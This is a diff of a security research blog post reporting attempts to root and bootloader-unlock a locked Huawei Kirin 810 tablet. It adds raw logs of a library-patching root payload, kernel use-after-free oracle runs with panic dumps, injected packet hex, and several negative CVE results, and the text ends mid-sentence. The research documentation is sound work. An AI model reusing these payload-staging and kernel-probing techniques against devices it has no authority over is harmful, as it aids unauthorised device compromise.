@@ -1,6 +1,6 @@
 ---
 layout: post
-title: "The Wall Held: Bootloader-Unlock and Kernel R/W Research on a Locked Huawei Kirin 810"
+title: "The Wall Held — A Technical Report on Bootloader-Unlock and Kernel R/W Research for a Locked Huawei Kirin 810"
 date: 2026-11-29 12:00:00
 description: "A detailed field report from 338 commits of research on a Huawei BAH3-W09 (Kirin 810) tablet: DirtyFrag code execution, 36 closed kernel/policy candidates, runtime GhostLock/TCP/XFRM probes, the pre-kernel bootloader trust boundary, and a native Debian userspace."
 tags: security research kernel bootloader huawei arm64
@@ -26,6 +26,36 @@ what the device actually does in the relevant kernel paths, and what each result
 means. It is deliberately as complete about the **negative** results as the
 positive ones — on a fully patched, verified-boot device, proving *why* a route
 fails turns out to be most of the work.
+
+**Log conventions.** Unless stated otherwise, quoted logs, register dumps and
+command outputs are copied verbatim from the evidence files named above each
+block (timestamps and line prefixes preserved; long lines wrapped where marked).
+Paths starting with `research/`, `exploit/`, `scripts/` or `evidence/` are
+artifact paths inside the research workspace. Addresses are link-time unless
+followed by a slide; `ffffffffffffffff`-style values are `-errno` as printed by
+the probes. A raw-log appendix at the end collects the longer excerpts.
+
+**Redaction note.** Personal and deployment-specific identifiers have been
+redacted for publication: the device serial number is replaced by
+`<device-serial>`; Tailnet/LAN addresses appear as `<device-tailnet-ip>`,
+`<host-tailnet-ip>` or example ranges; account names, host names, SSH key
+material and local home paths are omitted. Technical specifics needed for
+reproducibility (model numbers, build IDs, kernel version, symbol names,
+offsets, hash values) are retained.
+
+### Document control
+
+| Field | Value |
+|---|---|
+| Document type | Technical report — hardware/software security assessment |
+| Report date | 2026-11-29 (matches the newest research artifact) |
+| Version | 1.0 |
+| Target | HUAWEI MatePad 10.4 `BAH3-W09` (Kirin 810 "orlando") |
+| Software baseline | Android 10 / EMUI 12, kernel `4.14.116` built 2024-05-28, AVB 1.1, bootloader locked, SELinux enforcing |
+| Scope | Black-box/white-box analysis of bootloader unlock and kernel R/W routes; delivery-chain development; post-exploitation environment |
+| Approval/safety envelope | No `boot`/`vbmeta`/`hhee`/`teeos`/`secure_storage` writes in the campaign; the only pre-campaign exceptions are the documented, backed-up 2026-11-01 plaintext NV/oeminfo experiments and two small scratch status writes to `misc`; device recoverable by reboot |
+| Primary source baseline | Research workspace commit `3368a58`; 338 commits (2026-11-11 → 2026-11-29); 140 research documents; 86 evidence directories; 7,641 tracked files |
+| Result | Kernel R/W **not achieved**; bootloader **still locked**; detailed positive and negative findings below |
 
 ---
 
@@ -165,6 +195,47 @@ with **zero** permissive domains or `typepermissive` declarations; `setenforce`
 returns `EINVAL` (`CONFIG_SECURITY_SELINUX_DEVELOP` off ⇒ the `selinux_enforcing`
 symbol does not even exist in the binary; the check is constant-folded).
 
+**Raw device reads.** From `research/artifacts/device-facts.txt` (2026-11-02):
+
+```text
+uname -a:
+  Linux localhost 4.14.116 #1 SMP PREEMPT Tue May 28 19:17:51 CST 2024 aarch64
+ro.product.model            BAH3-W09
+ro.product.name             BAH3-W09NM
+ro.board.platform           orlando
+ro.build.display.id         BAH3-W09 2.0.0.280(C636E1R1P1)
+ro.build.version.release    10
+ro.build.version.security_patch  2020-11-01
+ro.boot.vbmeta.device_state locked
+ro.boot.verifiedbootstate   green
+ro.boot.veritymode          enforcing
+ro.boot.selinux             enforcing
+efuse_status=0
+```
+
+From `research/kernel/cmdline.txt` (selected tokens; the full line is one
+space-separated string):
+
+```text
+... androidboot.selinux=enforcing buildvariant=user androidboot.swtype=normal
+fastboot_version=Chipset-orlando102.0.0.(1SYE)_FASTBOOT ...
+androidboot.serialno=<device-serial> ... bootlock=locked ...
+androidboot.hardware=kirin810 ... oba_version=20240528190630_OBA_VERSION ...
+androidboot.verifiedbootstate=green androidboot.veritymode=enforcing efuse_status=0
+androidboot.vbmeta.device_state=locked androidboot.vbmeta.avb_version=1.1
+androidboot.vbmeta.hash_alg=sha256 androidboot.vbmeta.size=27264
+androidboot.huawei_vbmeta.digest=ea09ed04e25563d7109775fa9091ed943a6cc2ad80d8384d608a7beda8926d17
+androidboot.vbmeta.invalidate_on_error=yes
+```
+
+The root shell identity, as printed by `id` over the port-4444 shell
+(`research/evidence/d2-rr11-20261118T194050Z/final-device-state.txt`):
+
+```text
+:/ # uid=0(root) gid=0(root) groups=0(root),3001(net_bt_admin),3002(net_bt),3003(inet),3004(net_raw),3006(net_bw_stats) context=u:r:shell:s0
+Enforcing
+```
+
 ### 2.2 The trust chain
 
 The boot chain is the standard Huawei Kirin one, split into two trust roots that
@@ -209,10 +280,13 @@ question into a grep. The decisive patterns:
 - **No domain has both.** `init` cannot execute data-labelled binaries; the
   `shell` domain cannot chroot. That single fact explains nearly every
   environment limitation in §13.
-- `init` may `setexec` (pass `setexeccon`) only to **itself**:
-  `(allow init self (process (setexec setfscreate setsockcreate)))` — not to
-  `shell`. (This is why the "true chroot from init" attempt in §13 failed; see
-  the AVC in that section.)
+- `init` holds `process setexec` on itself
+  (`(allow init self (process (setexec setfscreate setsockcreate)))`) and can
+  write an exec context such as `u:r:shell:s0`; the transition only lands in
+  the requested domain if the executed file is a valid **entrypoint** for it.
+  `shell` holds `entrypoint` only on `shell_exec` (`plat_sepolicy.cil:15418`,
+  `18614`) — which is why `/system/bin/sh` works in the init payload, while a
+  data-labelled `/bin/bash` does not (see the failed chroot attempt in §13.1).
 - `init` can transition to a set of domains, including **`bpfloader`**
   (`(allow init bpfloader (process (transition)))` at `plat_sepolicy.cil:18607`)
   — relevant to §11 because `bpfloader` is the only domain with BPF program-load
@@ -258,6 +332,34 @@ eliminated. The commit history intentionally preserves that reversal rather
 than hiding it. Every later phase follows the same rule: **the final verdict
 must come from the exact vendor binary or a runtime experiment, not from a
 source-version inference.**
+
+**Selected commit trail** (date, hash, subject; verbatim from
+`git log --date=short`, long subjects shortened with `…`):
+
+```text
+2026-11-11 3fa51a7  Unlock-Huawei: BAH3-W09 research workspace (bootloader unlock routes, kernel R/W verdicts, HKIP endgame, tooling)
+2026-11-12 af77253  Stage B PASSED: compat SET_REPLACE alive, kernel vanilla — CVE-2021-22555 GO
+2026-11-13 e86cdb6  Stage C CLOSED: CVE-2021-22555 absent on device (binary ground truth: no pad memset, memcpy bounded); kernel Image symbol/disasm capability established
+2026-11-13 54e0daf  Mali triage: /dev/mali0 open from app domain; CVE-2021-39793 absent (device has post-fix two-bit write test)
+2026-11-13 79f7442  mali: CVE-2023-4211 (P0 in-the-wild) CLOSED - device enforces single-page tracking VMA
+2026-11-15 1ca3f40  kernel: the toybox splice = HARD-BLOCKED (the 8-cycle campaign = the cbc silent fail; the rc = the ok but the bytes = the never land; …)
+2026-11-16 ed40a82  CVE-2026-98222 audit: encrypted-key datablob_len u16 truncation IS present, but NO-GO — no reachable domain holds a key-class write permission
+2026-11-16 e53ed93  xfrm CVE audit: 2026-98364 (bundle-create dev UAF) and 2026-64580 (xfrm6 double put) BOTH PRESENT
+2026-11-16 786dc0c  XfrmOracle app harness (pure-Java: v6 ESP transform + O_SYNC errno oracle + AF_UNIX skb spray) built+signed; …
+2026-11-18 c9fe389  D2 PROVEN: RR len=11 echoes in SYN-ACK, ireq_opt populated in system_server
+2026-11-18 0c26058  GhostLock final oracle: capability-free sched_setattr nice=19 consumer
+2026-11-18 900e983  Record GhostLock ORACLE POSITIVE: controlled forged-waiter consumption proven
+2026-11-18 ee2a62b  XFRM oracle: rapid tun cycle for device-lifetime race safe oracle
+2026-11-19 2fb27d1  Consolidate strategy shift: vendor ioctl audit closed; bootloader unlock needs signed RDLOCK/TEE exploit, not kernel R/W
+2026-11-19 9c949bd  Native Debian 12 (bookworm) userspace on device: rootfs, loader wrappers, launcher, SELinux chroot analysis
+2026-11-20 338c734  Demonstrate init -> bpfloader domain transition; document BPF prog-load path
+2026-11-20 63ca7b2  XFRM persistent-route experiment: 2000 tun cycles, 8379 sends, zero ENODEV/bundle errors
+2026-11-20 d9ce23d  XFRM third arrangement: transform created while tun up; 2000 cycles, 4353 sends, zero ENODEV
+2026-11-20 dec7f32  Isolate bpfloader stage-2: property-only path also triggers RDR reset; document terminal block
+2026-11-21 f342e24  Evaluate Shroot: static binary runs but ENOSYS on kernel 4.14 (requires 5.15); no kernel R/W value
+2026-11-22 cbf0e9d  Test init-domain chroot payload; true chroot closed (see §13.1)
+2026-11-29 3368a58  Evaluate LSPrivilege: confirms GhostLock primitive but requires kernel 5.x/6.x, unusable on 4.14
+```
 
 ---
 
@@ -432,6 +534,48 @@ Key mechanics as documented:
   `/system`; the device still boots, and root can be re-armed with
   `get-root.sh`.
 
+**A real DirtyFrag patcher transcript** (`report.txt` after a successful
+`libbase` arm; verbatim from
+`research/evidence/logserver-exec/report-cycle9-PATCHED_PROP.txt`, unchanged
+lines only, long value trimmed at `…`):
+
+```text
+patcher=/data/user/0/org.local.huawei.dirtytest/files/dflibbase size=92224 exec=true
+payload=/data/user/0/org.local.huawei.dirtytest/files/rootshell.bin size=344
+ipsec encapPort=50614 spi=930713673 senderPort=50344
+patcher output:
+rc=0
+symbol=_ZN7android4base10LogMessageD2Ev vaddr=54c3000000000000
+ file_off=50004 size=1016
+payload_len=344
+phase1 ret
+phase2 payload
+phase3 branch
+entry_block=c0035fd604000014fa6703a9f85f04a9
+PATCHED
+…
+sh-target=/system/bin/sh
+elf64 entry vaddr=00b0000000000000
+ file_off=45056
+…
+payload_sh_len=596
+entry_sh_block=88e9001401000014ffc300d1fd7b02a9
+cave_sh_block=ff0740d1ff0740d1e9858cd2a9ccaef2
+PATCHED_SH
+…
+PATCHED_PROP
+DONE: libbase patched (payload armed for init)
+```
+
+The fields tell the whole story of a successful arm: the `ipsec` line (an
+encap port, SPI and sender port) confirms the app really is using an
+IpSecManager ESP association; `file_off=50004` and `file_off=45056` are the
+`libbase` `LogMessage` slot and the `/system/bin/sh` ELF entry; `phase1 ret`,
+`phase2 payload`, `phase3 branch` show the staged write; and `PATCHED` /
+`PATCHED_SH` / `PATCHED_PROP` are the patcher's phase acknowledgements. A
+"payload_len=889" or "payload_len=892" line instead of `344` is how later
+arming runs are identified (the payload is copied out of `rootshell.bin`).
+
 ### 5.3 What root actually is
 
 The root shell is uid 0 in `u:r:shell:s0`:
@@ -488,6 +632,34 @@ it, the following were tested and logged in `evidence/unlock-report-20261101.md`
    Android-side policy record, **not** a verified-bootloader control, and was
    deliberately not modified.
 
+**Raw fastboot transcripts.** From `evidence/nv-fblock-zero-20261101-223310.log`
+(after the FBLOCK write) :
+
+```text
+=== fastboot oem get-bootinfo ===
+(bootloader)  locked
+OKAY [  0.001s]
+Finished. Total time: 0.001s
+=== fastboot oem get-product-model ===
+(bootloader) BAH3-W09
+OKAY [  0.007s]
+Finished. Total time: 0.007s
+```
+
+From `evidence/fastbootd-unlock-20261101-225314.log` (userspace fastbootd):
+
+```text
+FAILED (remote: 'Unrecognized command flashing unlock')
+fastboot: error: Command failed
+```
+
+and, from the unlock report's other fastbootd probes:
+
+```text
+fastboot oem unlock                 -> Not support to do OEM command
+fastboot flashing get_unlock_ability -> Unrecognized command
+```
+
 **TEE detours.** `teeos` firmware build strings read from the image were
 `inse2022-07-19 20:30:38`; plausible TEE CVEs (CVE-2021-39994, -40022, -40036)
 could not be confirmed against encrypted firmware. An init-domain test
@@ -535,6 +707,30 @@ and demonstrated impact. A candidate was not promoted on version numbers; every
 | **CVE-2021-22555** — x_tables compat pad OOB zero-write | Device `xt_compat_target_from_user` has **no pad `memset` at all** (dead-code eliminated); `pad` only feeds size accounting; user-length `memcpy` fully bounded. Also no 32-bit `CAP_NET_ADMIN` context exists (netd is 64-bit; only five 32-bit binaries, all app-domain). |
 | CVE-2023-35001 — nft_byteorder OOB | Device codegen uses the correct 2-byte stride; not vulnerable. |
 | CVE-2023-32233 and the post-2022 nft set-lifecycle family | **No nft set types are compiled at all** (`nf_tables_set_types` empty; no `NFT_SET_HASH/RBTREE/BITMAP`). Structurally unreachable. |
+
+**The exact-image evidence for CVE-2021-22555**, quoted from the committed
+ground-truth note `research/evidence/stage-c-probe-20261112/README-cve-22555-analysis.txt`:
+
+```text
+Stage C / CVE-2021-22555 binary ground truth (2026-11-13)
+
+Source data: boot partition dump boot_dump.img (read-only via dfget
+init-domain server, /dev/block/mmcblk0p48) -> gzip kernel at 0x800 ->
+/tmp/opencode/kernel.bin (52,631,564 B arm64 Image) -> vmlinux-to-elf
+1.4.0 (base ffffff8008080000) -> llvm-objdump.
+
+Key facts (see doc 6.5):
+- xt_compat_target_from_user.cfi @ ffffff8009993508: memcpy length is
+  USER tsize-32 (sub x2, x21, #0x20 after ldrh w21,[x0]); NO pad memset
+  anywhere in the function (no pad computation, no bl memset).
+- Same for xt_compat_match_from_user.cfi @ ffffff8009993a38.
+- xt_compat_check_entry_offsets.cfi @ ffffff8009993f54: tsize >= 32 and
+  target_offset + tsize <= next_offset enforced (unsigned).
+- Vanilla v4.14.1..v4.14.116 upstream x_tables.c HAVE the pad memset in
+  both functions; the device lacks it => Huawei base diverges from
+  vanilla 4.14. Saved local xt_tables_414y.c matches the DEVICE.
+=> CVE-2021-22555 OOB write primitive absent on this device; K3 CLOSED.
+```
 
 ### 7.2 Mali GPU (nine candidates)
 
@@ -716,6 +912,47 @@ The vulnerable state was reached at runtime from a privileged context:
   `07 0B 0C 7F000001 7F000001 00` (RR echoed, pointer advanced 4→12, both slots
   filled). That is direct proof that `ireq_opt` was allocated and populated.
 
+**The captured D2 proof**, verbatim from
+`research/evidence/d2-rr11-20261118T194050Z/epoch1-decode-immediate.txt`
+(the 980-byte `d2_rr11.bin`; one raw-capable record decoded):
+
+```text
+=== probe_exfil_3903.bin len=328 ===
+  PRB5: id0=0(0x0) id1=723(0x2d3) id2=0(0x0) id3=724(0x2d4) id4=1953724787(0x74737973) id5=19117(0x4aad)
+  ** RAW-CAPABLE ** domain=syst rawfd=724 inject=52 port=19117 bind=0 listen=0 snifffd=726
+    recvfrom[0]: len=52 flags=0x02 sport=0x419c
+    recvfrom[1]: len=56 flags=0x12 sport=0xad4a
+    recvfrom[2]: len=122 flags=0x00 sport=0x0000
+    capture[0:60] = 4800003800004000400623b57f0000017f000001070b0c7f0000017f000001004aad9c41555a2df4123456796012fffffe2000000204ffd779000000
+    SYN-ACK IP IHL = 32 B ; first-24-bytes u32s = 0x48000038 0x00004000 0x400623b5 0x7f000001 0x7f000001 0x070b0c7f
+    capture TCP sport = 0xad4a (probe port 0xAD4A) ; 07 0B at IP-options offset 20? True (IHL>5: True)
+    RR11 ECHO (D2)? True   |   07 09 anywhere? False
+    matched SYN-ACK recvs: [(56, 18, 44362)]
+    >>> D2 PROVEN: RR(len=11) echoed in SYN-ACK IP options <<<
+
+========== SUMMARY ==========
+files=4 raw_capable_records=1 probe_port_SYNACKs=1 RR11_echo_records=1
+```
+
+The packet builder's self-check (`d2-rr11-20261118T194050Z/verifier-output.txt`)
+before injection confirms the RR option really was 11 bytes and checksums
+valid:
+
+```text
+packet len = 52
+packet hex = 480000341234400040061c827f0000017f000001070b040000000000000000019c414aad12345678000000005002000062450000
+IP  header (32 B) = 480000341234400040061c827f0000017f000001070b04000000000000000001
+TCP header (20 B) = 9c414aad12345678000000005002000062450000
+stored IP checksum  = 0x1c82
+stored TCP checksum = 0x6245
+IP  header sum (32 B) = 0xffff
+TCP pseudo+header sum = 0xffff
+ALL CHECKS PASS
+```
+
+`d2_rr11.bin` is 980 bytes (md5 `147ced2e1b78218874a85495289499cd`) — inside
+the 1000-byte `libbase` blob budget.
+
 ### 8.3 Why it was closed for exploitation
 
 - The race is a true **~100–500 ns** window (`tcp_v4_send_synack` path) with a
@@ -796,6 +1033,60 @@ Two important corrections were recorded in the evidence:
   argument in `rt_mutex_adjust_prio_chain`), not the forged lock value; an
   earlier claim that `+0x160` dereferences `x3` was wrong and retracted in the
   x24 findings.
+
+**The positive oracle's stdout.** The final `sched_setattr(nice=19)` oracle
+(`ghostlock-sched-consumption-20261119T012917Z/sched-run1-stdout.txt`) printed
+until the kernel died (the connection was cut at `CONSUMER_GO`):
+
+```text
+=== GHOSTLOCK ORACLE (PoC-faithful) ===
+STAGE_B_ORACLE_DEADLOCKSEEN_PSELECT
+WAITER_TID=0000000000003807
+LOCK_PI_CHAIN=0000000000000000
+LOCK_PI_TARGET=0000000000000000
+PARENT_READY
+CMP_REQUEUE_PI=ffffffffffffffdd
+DEADLOCK_SEEN_SET
+WAIT_REQUEUE_PI=ffffffffffffff92
+WAITER_SAW_DEADLOCK
+```
+
+`CMP_REQUEUE_PI = -35 = -EDEADLK`; the consumer's `sched_setattr` then walked
+the stale chain and faulted. The later mapped-lock run (same fault site, slide
+made explicit in the log) gives the full register/stack picture
+(`mapped-lock-run-20261119T032849Z/panic-kmsg-verbatim.txt`; excerpt, line
+prefix trimmed at the timestamp):
+
+```text
+[  331.563232s][pid:8609,cpu3,glmapped,0][<ffffff8515026e08>] rt_mutex_adjust_prio_chain+0x160/0xde4
+[  331.563232s][pid:8609,cpu3,glmapped,1][<ffffff8515027c0c>] rt_mutex_adjust_pi+0x15c/0x1cc
+[  331.563262s][pid:8609,cpu3,glmapped,2][<ffffff8514fbb030>] __sched_setscheduler+0xfe0/0x16e4
+[  331.563293s][pid:8609,cpu3,glmapped,3][<ffffff8514fc3998>] SyS_sched_setattr+0x2a4/0x374
+[  331.563629s][pid:8609,cpu3,glmapped,7]Code: b9400388 11000508 b9000388 f9800311 (885fff08)
+[  331.563659s][pid:8609,cpu3,glmapped,9]Kernel panic - not syncing: Fatal exception
+…
+[  331.575469s][pid:8609,cpu3,glmapped,6]Kernel Offset: 0x50ce00000 from 0xffffff8008000000
+```
+
+And the waiter-task stack dump from the same run
+(`research/evidence/waiter-readback-20261119/FINDINGS.md`), showing the stamped
+`prio` marker actually present on the waiter's kernel stack:
+
+```text
+    bec0: 0  0x230a50  1  0xa
+    bee0: 0x230a90  0  4949494949494949  0      <-- forged prio marker
+    bf00: 0x40  0x2208c7  0  0
+```
+
+```text
+waiter base = prio_addr - 0x40 = 0xfffffffca0e1bea8
+lock @ waiter+0x38 = 0xfffffffca0e1bee0 = 0x0000000000230a90 (from dump)
+```
+
+The earlier register/stack walk-through that produced the `x24 = 0` correction
+(and the `PSELECT6_FIRST=fffffffffffffff7` = `-EBADF` run where the forged
+waiter was never reached) is kept in the same evidence directory for
+provenance.
 
 **What this proves:** a genuine read-side UAF with attacker-controlled stack
 data on this exact vendor build. **What it does not prove:** any kernel write,
@@ -908,6 +1199,69 @@ the splice verified byte-for-byte (889 B at file offset 50020) — but the netd
 `~LogMessage` hook proved **inert**: the gate file `.cycF` was never created
 despite active netd logging. The netd cycler route is closed.
 
+**Raw XFRM evidence.** From `xfrm-cycle-oracle-20261119T041904Z/`:
+
+```text
+# routing-proof.txt
+fe80::1 from :: dev tun0 table 1013 proto kernel src fe80::f6d0:e4ba:a09d:fa5d metric 256 pref medium
+---
+13: tun0: <POINTOPOINT,UP,LOWER_UP> mtu 1500 state UNKNOWN qlen 500
+    inet6 fd00:1234::1/64 scope global 
+    inet6 fe80::f6d0:e4ba:a09d:fa5d/64 scope link stable-privacy
+
+# cycle-during-spray.txt (first/last lines)
+CYCLE i=0 fd=73 ok=1 fail=0
+CYCLE i=25 fd=73 ok=26 fail=0
+CYCLE i=50 fd=73 ok=51 fail=0
+CYCLE i=75 fd=73 ok=76 fail=0
+CYCLE i=100 fd=73 ok=101 fail=0
+
+# errno-dist-cycling.txt — errno value, count
+  22684 0        # bundle created
+ 298536 17       # EEXIST baseline (no tun0 route; fallback path)
+   1207 101      # ENETUNREACH during tun down
+```
+
+`CYCLE END ok=726 fail=0` (726 successful establishes/tears); no errno 19, and
+`xfrm-stat-before.txt` equals `xfrm-stat-after.txt`:
+
+```text
+XfrmOutBundleGenError   0
+XfrmOutBundleCheckError 0
+XfrmOutNoStates         0
+```
+
+From the single-teardown safe oracle (`xfrm-safe-oracle-20261119T041426Z/REPORT.md`):
+
+```text
+04:15:20.625 errno flip #1 -> 0 (null)                 <-- BASELINE: send succeeds
+04:15:50.397 errno flip #410052 -> 101 (ENETUNREACH)   <-- ~0.18 s after
+                                                        RTM_DELLINK teardown
+"After teardown: only flip to 101 (ENETUNREACH), no 19/ENODEV, no other value."
+```
+
+From the two 2026-11-20 runs (`xfrm-persistent-route-20261120/REPORT.md`,
+`xfrm-tunbound-transform-20261120/REPORT.md`):
+
+```text
+[persistent dummy0 route + separate tun cycle]
+CYCLE START n=2000 -> CYCLE END ok=2000 fail=0
+oracle.log: TOTAL=8379, 8379 x errno 0
+-ENODEV (19): 0     ENETUNREACH (101): 0
+XfrmOutBundleGenError=0  XfrmOutBundleCheckError=0  XfrmOutNoStates=0
+
+[tun-bound transform (TUNBOUND_SPRAY)]
+send socket bound to src=fe80::8cac:cbff:feb9:9520%dummy0
+TUNBOUND: creating transform while tun0 is UP
+P1: v6 transport transform applied spi=1420056342
+CYCLE END ok=2000 fail=0
+oracle.log: TOTAL=4353, 4353 x errno 0     -ENODEV (19): 0
+```
+
+The five commands (`CYCLE_ON`, `TUN_STATUS`, etc.) and the `oracle.log` format
+`<seq> <errno> <ns>` are defined in `XfrmOracleActivity.java`; the errno 19
+count was checked with `sort | uniq -c`.
+
 ### 10.3 Why every arrangement missed the window
 
 The CVE needs the **freed** net_device to be the one inside `xfrm_dst->u.dst.dev`:
@@ -987,6 +1341,16 @@ never disproven). But the follow-up tests failed:
   marker-only variant that only wrote `bpf.progs_loaded=STG2OK` triggered the
   vendor RDR watchdog reset (`blackbox: reboot now! coreid mask[0x1]`).
 
+The vendor watchdog reset signature (verbatim from
+`research/evidence/last_kmsg_rawsock_window.txt:15297-15299`, and repeated in
+every watchdog capture):
+
+```text
+[  680.773773s][pid:1,cpu2,init,3][blackbox]:reboot priority[Now], need reboot flag[false] syserr list[empty], coreid mask[0x1]
+[  680.773803s][pid:1,cpu2,init,4][blackbox]:reboot now!
+[  680.773803s][pid:1,cpu2,init,5][blackbox]:rdr_hisiap_reset start
+```
+
 The reason is structural: the shared `libbase` splice executes the stage-2 code
 in **every** process that calls `~LogMessage`, and the property-change
 feedback path re-enters init's patched destructor. Stopping was the right call;
@@ -996,16 +1360,25 @@ BPF payload in that domain (no exec of attacker code except `/system/bin/bpfload
 
 ### 11.4 A probe of the global syscall surface
 
-A custom init-domain payload (`initprobe.S`) called six classic enablers and
-wrote raw results. **Every one returned `-38` = `ENOSYS`** — and this was the
-same in the `init` domain, not just the shell:
+A custom init-domain payload (`initprobe.S`, 333 B, 0 relocations) called six
+classic enablers and wrote raw results. **Every one returned `-38` = `ENOSYS`**
+— and this was the same in the `init` domain, not just the shell. The payload
+(`research/evidence/init-syscall-probe-20261120/FINDINGS.md`) decoded the
+48-byte output file:
 
-```
-userfaultfd = -38   msgget = -38   shmget = -38   semget = -38
-bpf         = -38   perf_event_open = -38
+```text
+userfaultfd        = -38  (ENOSYS)
+msgget             = -38
+shmget             = -38
+semget             = -38
+bpf                = -38
+perf_event_open    = -38
 ```
 
-So the absence is a global seccomp wall, not a shell-domain policy. (Later,
+The probe's output was written in `init` to `/data/misc/initprobe.out` (init's
+`relabelto` to `shell_data_file` let the shell read it), then read from the
+host. The raw six signed 64-bit words were `2v/////////a/////////9r/////////…`
+(base64). So the absence is a global seccomp wall, not a shell-domain policy. (Later,
 `bpf` from `init` was still reachable via the `bpfloader` transition, which is
 the twist above.) `CONFIG_SYSVIPC` absence and `# CONFIG_DEVMEM is not set`
 also explain the `/dev/mem` absence.
@@ -1109,19 +1482,22 @@ The proof was completed in three independent forms:
 
 - **Domain intersection:** only `init`, `vold`, `otapreopt_chroot` hold
   `sys_chroot`; only `shell` may execute `shell_data_file`. No domain has both.
-- **`init` cannot setcon to shell:** `setexeccon("u:r:shell:s0")` is denied
-  because `(allow init self (process (setexec …)))` allows *self* only. An
+- **The exec-context trick does not survive a data-labelled `/bin/bash`.**
+  In `initpayload.S`, `init` writes `u:r:shell:s0` to `/proc/self/attr/exec`
+  and execs `/system/bin/sh` (`shell_exec`), for which `shell` holds the
+  `entrypoint` permission — the transition lands in `u:r:shell:s0`. But an
   892-byte init payload (`initpayload_debian.S`) that forks a server on
-  `@dfdeb` and does `setexeccon → chroot → exec /bin/bash` actually fired
-  (`@dfdeb` appeared in `/proc/net/unix`), but connecting produced the AVC:
+  `@dfdeb` and does `setexeccon → chroot → exec /bin/bash` produced the AVC
+  below even though `@dfdeb` did appear in `/proc/net/unix`:
 
   ```
   avc: denied { execute } for pid=7128 comm="init" name="bash"
     dev="mmcblk0p78" ino=452010 scontext=u:r:init:s0
     tcontext=u:object_r:shell_data_file:s0 tclass=file permissive=0
   ```
-  The `setexeccon` was silently ineffective; the exec stayed in `init` domain,
-  which cannot execute `shell_data_file`.
+  `shell` holds no `entrypoint` permission on `shell_data_file`, so the
+  transition does not take effect; the exec stays in the requesting `init`
+  context, which has no `execute` permission on `shell_data_file`.
 - **init relabel / memfd / setcon closed:** init may relabel only to eight
   targets (`base_typeattr_475`, `debugfs_type`, …), none an executable type;
   `shell_data_file` is explicitly excluded from its `relabelfrom` set; the
@@ -1142,10 +1518,85 @@ maximum-permission native environment achievable without a true chroot.
 | Unified shim | `debian-shim.so` (LD_PRELOAD), symbol versions `GLIBC_2.17/2.28/2.33`; covers path redirection for `/etc /usr /var /run /lib /bin /sbin`, `stat`/`statx`/`fstatat`, `link`/`linkat` emulated as copy (SELinux denies `link` on `shell_data_file`, which breaks `dpkg`'s `status-old` backup), synthetic passwd/group, `set*id`/`get*id`, `execve` re-routing, `chroot` no-op, and `chmod`/`chown` on `/dev/pts/*` for the PTY |
 | dpkg | `dpkg-wrap` sets `DPKG_ADMINDIR`, `DPKG_ROOT`, `PATH`, invokes with `--root=$D --force-not-root --force-script-chrootless --no-debsig` |
 | apt | config pins `Dir::dpkg::{cputable,tupletable,triplettable}`, all `Dir::Etc/State/Cache/Bin`, a `Dir::Etc::parts` placeholder to avoid the `dpkg-preconfigure` hook, and injects the host proxy; `apt-get update` and install of `sl`, `htop`, `tree`, `wget`, `jq`, `nodejs` verified |
-| Networking | host `proxy.py` (HTTP + HTTPS CONNECT) bound to host tailnet `100.77.99.94:3129`; apt wrappers inject `Acquire::http::Proxy`; Tailscale Android app (v1.104.4) gives the device `tun0` at `100.78.37.125` and includes the shell in the VPN route |
+| Networking | host `proxy.py` (HTTP + HTTPS CONNECT) bound to the host tailnet address `<host-tailnet-ip>:3129`; apt wrappers inject `Acquire::http::Proxy`; Tailscale Android app (v1.104.4) gives the device `tun0` at `<device-tailnet-ip>` and includes the shell in the VPN route |
 | SSH | Dropbear 2022.83 on port 40442 (port 22 unavailable: `shell` lacks `net_bind_service`; port 40328 earlier) with pubkey-only auth and a `debssh-shell` login wrapper; host `~/.ssh/config` alias `bah3-w09`; interactive PTY fixed by neutralizing `chmod`/`chown` on `/dev/pts/*` |
 | Developer tools | Node.js 18.20.4, Claude Code 2.1.328, OpenAI Codex 0.170.0, opencode 1.19.6, Tailscale CLI 1.104.7 installed as standalone arm64 binaries; `HTTP(S)_PROXY` env exported in the login shell (otherwise `EAI_AGAIN` in Claude Code) |
 | Limits (honest) | Not a chroot: absolute paths are redirected by the shim; session `/tmp` is Android's root; `/usr/bin/...` may show odd errors for `statx`-bypassing tools; the shim has no `link`/socket-file support; a real Dropbear daemon also needs socket/PTY workarounds |
+
+**Verification transcript (selected lines from the 2026-11-19 sessions).**
+All commands ran through the Debian login shell (`deb.sh` or
+`ssh bah3-w09`), i.e. inside the shim environment above:
+
+```text
+# identity and kernel as seen by the Debian userland
+uid=0(root) gid=0(root) groups=0(root),3001,3002,3003,3004,3006
+Linux localhost 4.14.116 #1 SMP PREEMPT Tue May 28 19:17:51 CST 2024 aarch64 GNU/Linux
+Debian GNU/Linux 12 (bookworm)   /   debian_version 12.15
+
+# launcher environment
+SHIM=debian-shim.so
+LD_PRELOAD=/data/local/tmp/debian-shim.so
+APT_CONFIG=/data/local/tmp/deb-apt.conf
+TMPDIR=/data/local/tmp/debtmp
+PATH=/data/local/tmp/debbin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/system/bin
+
+# package state
+$ dpkg -l | grep -c '^ii'
+209      # this snapshot; 210 after wget, 221 at final cleanup
+$ dpkg -s htop | grep -E '^(Status|Version):'
+Status: install ok installed
+Version: 3.2.2-2
+$ htop --version
+htop 3.2.2
+$ dpkg -s sl | grep -E '^(Status|Version):'
+Status: install ok installed
+Version: 5.02-1
+$ dpkg -s tree | grep -E '^(Status|Version):'
+Status: install ok installed
+Version: 2.1.0-1
+$ tree --version
+tree v2.1.0 (c) 1996 - 2022 by Steve Baker, Thomas Moore, Francesc Rocher, Florian Sesser, Kyosuke Tokoro
+
+# a live apt install over SSH (through the auto-proxy wrapper)
+Get:1 http://deb.debian.org/debian bookworm/main arm64 wget arm64 1.21.3-1+deb12u1 [922 kB]
+Fetched 922 kB in 0s (8908 kB/s)
+Selecting previously unselected package wget.
+Unpacking wget (1.21.3-1+deb12u1) ...
+Setting up wget (1.21.3-1+deb12u1) ...
+$ dpkg -s wget | grep -E '^(Status|Version):'
+Status: install ok installed
+Version: 1.21.3-1+deb12u1
+$ wget --version | head -1
+GNU Wget 1.21.3 built on linux-gnu.
+
+# apt + DNS via the tailnet proxy (host <host-tailnet-ip>:3129)
+$ TMPDIR=/data/local/tmp/debtmp apt-get update 2>&1 | tail -3
+Hit:1 http://deb.debian.org/debian bookworm InRelease
+Reading package lists...
+W: Unable to read /data/local/tmp/debian/etc/apt/no-parts/ - DirectoryExists (2: No such file or directory)
+```
+
+The interactive SSH login itself is delivered by Dropbear (public-key only;
+`-p 40442`, host alias `bah3-w09`), using the `debssh-shell` wrapper to set
